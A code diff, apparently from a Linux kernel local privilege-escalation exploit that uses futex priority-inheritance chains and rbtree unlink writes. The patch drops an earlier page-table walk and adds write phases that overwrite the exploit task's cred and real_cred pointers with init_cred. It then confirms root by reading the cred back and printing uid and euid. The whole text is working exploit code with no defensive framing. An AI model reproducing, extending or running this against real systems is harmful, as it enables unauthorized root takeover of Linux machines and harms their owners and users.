@@ -539,6 +539,7 @@ static uint64_t slide_chain_node, slide_chain_task;
 static uint64_t slide_chain_mm, slide_chain_pgd, slide_chain_memstart;
 static uint64_t slide_chain_payva, slide_chain_phys, slide_chain_rparent;
 static int slide_chain_phase, slide_chain_done;
+static volatile uint64_t slide_chain_wp, slide_chain_wl;
 static volatile int slide_chain_active;
 static int slide_chain_fires;
 
@@ -559,7 +560,6 @@ static uint64_t slide_chain_phys2va(uint64_t pa) {
 }
 
 static uint64_t slide_chain_addr(void) {
-  uint64_t va = slide_chain_payva;
   switch (slide_chain_phase) {
   case 0:
     return slide_chain_node + CHAIN_TASKS_PREV;
@@ -569,22 +569,10 @@ static uint64_t slide_chain_addr(void) {
     return slide_chain_task + CHAIN_REAL_PARENT;
   case 3:
     return slide_chain_rparent + CHAIN_COMM_OFF;
-  case 4:
-    return slide_chain_task + CHAIN_MM_OFF;
-  case 5:
-    return slide_chain_mm + CHAIN_PGD_OFF;
   case 6:
-    return CHAIN_MEMSTART + slide_slide;
-  case 7:
-    return slide_chain_pgd + 8ULL * ((va >> 30) & 0x1ffULL);
-  case 8:
-    return slide_chain_phys2va(slide_chain_phys) +
-           8ULL * ((va >> 21) & 0x1ffULL);
-  case 9:
-    return slide_chain_phys2va(slide_chain_phys) +
-           8ULL * ((va >> 12) & 0x1ffULL);
+    return slide_chain_task + CHAIN_CRED_OFF;
   default:
-    return 0;
+    return 0; /* write phases carry no address */
   }
 }
 
@@ -612,6 +600,24 @@ static void slide_chain_feed(uint64_t v) {
   int step = slide_chain_phase;
   if (slide_chain_done)
     return;
+  if (step == 4 || step == 5) {
+    /* write phases: the readback is meaningless (the boot_id slot is not
+     * the target), so advance unconditionally */
+    if (step == 4) {
+      /* the real_cred write landed; arm the cred write */
+      slide_chain_wp = slide_chain_task + CHAIN_CRED_OFF - 8;
+      slide_chain_phase = 5;
+      pr_success("slide CHAIN WRITE real_cred task=%016llx at=%016llx\n",
+                 (unsigned long long)slide_chain_task,
+                 (unsigned long long)slide_chain_wp);
+    } else {
+      slide_chain_phase = 6;
+      pr_success("slide CHAIN WRITE cred task=%016llx at=%016llx\n",
+                 (unsigned long long)slide_chain_task,
+                 (unsigned long long)slide_chain_wp);
+    }
+    return;
+  }
   if (slide_chain_bad(v, step)) {
     if (++slide_chain_retry <= 8) {
       pr_warning("slide CHAIN miss step=%d retry=%d val=%016llx\n", step,
@@ -638,6 +644,7 @@ static void slide_chain_feed(uint64_t v) {
     if (v == CHAIN_COMM_VAL) {
       pr_success("slide CHAIN exploit task=%016llx\n",
                  (unsigned long long)slide_chain_task);
+      slide_chain_wp = slide_chain_task + CHAIN_REAL_CRED_OFF - 8;
       slide_chain_phase = 4;
     } else if (v == CHAIN_CHILD_VAL) {
       slide_chain_phase = 2;
@@ -654,6 +661,9 @@ static void slide_chain_feed(uint64_t v) {
       slide_chain_task = slide_chain_rparent;
       pr_success("slide CHAIN exploit task=%016llx via real_parent\n",
                  (unsigned long long)slide_chain_task);
+      /* arm the first write BEFORE the fire: the stamp is built by the
+       * waiter thread from these values */
+      slide_chain_wp = slide_chain_task + CHAIN_REAL_CRED_OFF - 8;
       slide_chain_phase = 4;
     } else {
       pr_warning("slide CHAIN parent comm mismatch %016llx\n",
@@ -661,51 +671,17 @@ static void slide_chain_feed(uint64_t v) {
       slide_chain_done = -1;
     }
     break;
-  case 4:
-    slide_chain_mm = v;
-    slide_chain_phase = 5;
-    break;
-  case 5:
-    slide_chain_pgd = v;
-    slide_chain_phase = 6;
-    break;
   case 6:
-    slide_chain_memstart = v;
-    slide_chain_phase = 7;
-    break;
-  case 7:
-    if ((v & 3) != 3) {
-      pr_warning("slide CHAIN bad pgd entry %016llx\n",
+    if (v == SLIDE_INIT_CRED_IMAGE + slide_slide) {
+      pr_success("slide CHAIN ROOT cred set task=%016llx cred=%016llx\n",
+                 (unsigned long long)slide_chain_task,
+                 (unsigned long long)v);
+      slide_chain_done = 1;
+    } else {
+      pr_warning("slide CHAIN cred verify failed val=%016llx\n",
                  (unsigned long long)v);
       slide_chain_done = -1;
-      break;
     }
-    slide_chain_phys = v & CHAIN_PTE_MASK;
-    slide_chain_phase = 8;
-    break;
-  case 8:
-    if ((v & 3) != 3) {
-      pr_warning("slide CHAIN bad pmd entry %016llx\n",
-                 (unsigned long long)v);
-      slide_chain_done = -1;
-      break;
-    }
-    slide_chain_phys = v & CHAIN_PTE_MASK;
-    slide_chain_phase = 9;
-    break;
-  case 9:
-    if ((v & 3) != 3) {
-      pr_warning("slide CHAIN bad pte entry %016llx\n",
-                 (unsigned long long)v);
-      slide_chain_done = -1;
-      break;
-    }
-    slide_chain_phys = (v & CHAIN_PTE_MASK) + (slide_chain_payva & 0xfff);
-    pr_success("slide CHAIN PAYLOAD va=%016llx phys=%016llx kva=%016llx\n",
-               (unsigned long long)slide_chain_payva,
-               (unsigned long long)slide_chain_phys,
-               (unsigned long long)slide_chain_phys2va(slide_chain_phys));
-    slide_chain_done = 1;
     break;
   }
   pr_info("slide CHAIN step=%d val=%016llx task=%016llx done=%d\n", step,
@@ -862,7 +838,23 @@ static void slide_stamp_build(int k) {
       q[0] = (uint64_t)strtoull(qe, NULL, 16);
       q[3] = q[0];
     }
-    if (slide_chain_active) {
+    if (slide_chain_active && slide_chain_phase >= 4 &&
+        slide_chain_phase <= 5) {
+      /* write phase: W1 *(L)=P and W2 *(P+8)=L. P = init_cred (real root
+       * creds), L = the exploit task's cred / real_cred field. W2's side
+       * effect hits init_cred+8 (gid/suid of the static cred), which is
+       * harmless for a uid check. */
+      q[0] = slide_chain_wp;              /* tree_entry.rb_parent_color */
+      q[1] = SLIDE_INIT_CRED_IMAGE + slide_slide; /* rb_right */
+      q[2] = 0;                           /* rb_left == NULL: only
+                                           * __rb_change_child runs and it
+                                           * stores rb_right into P+8, with
+                                           * no rb_set_parent_color write
+                                           * into the (read-only) target */
+      q[3] = q[0];
+      q[4] = q[1];
+      q[5] = 0;
+    } else if (slide_chain_active) {
       uint64_t a = slide_chain_addr();
       q[0] = a;
       q[3] = a;
@@ -1281,6 +1273,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
 
 void *slide_waiter_thread(void *arg __attribute__((unused))) {
   int tid = (int)SYSCHK(syscall(SYS_gettid));
+  pin_to_core(WAITER_CORE);
   atomic_store(&slide_waiter_tid, tid);
 
   if (futex_op(&slide_f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0) != 0) {
@@ -1768,6 +1761,12 @@ int slide_leak_kernel_base(void) {
       pb[pn > 0 ? pn : 0] = 0;
       pr_info("slide probe: slide=%016llx bootid=%s\n",
               (unsigned long long)slide_slide, pb);
+    }
+    if (getenv("GHOSTLOCK_CHAIN")) {
+      /* The chain's write phase points our cred at init_cred; the parent
+       * is the task the chain targets, so this is the root proof. */
+      pr_success("slide CHAIN parent uid=%d euid=%d gid=%d egid=%d\n",
+                 (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
     }
     if (changed) {
       /* The served bytes changed: with the buffer payload this is the
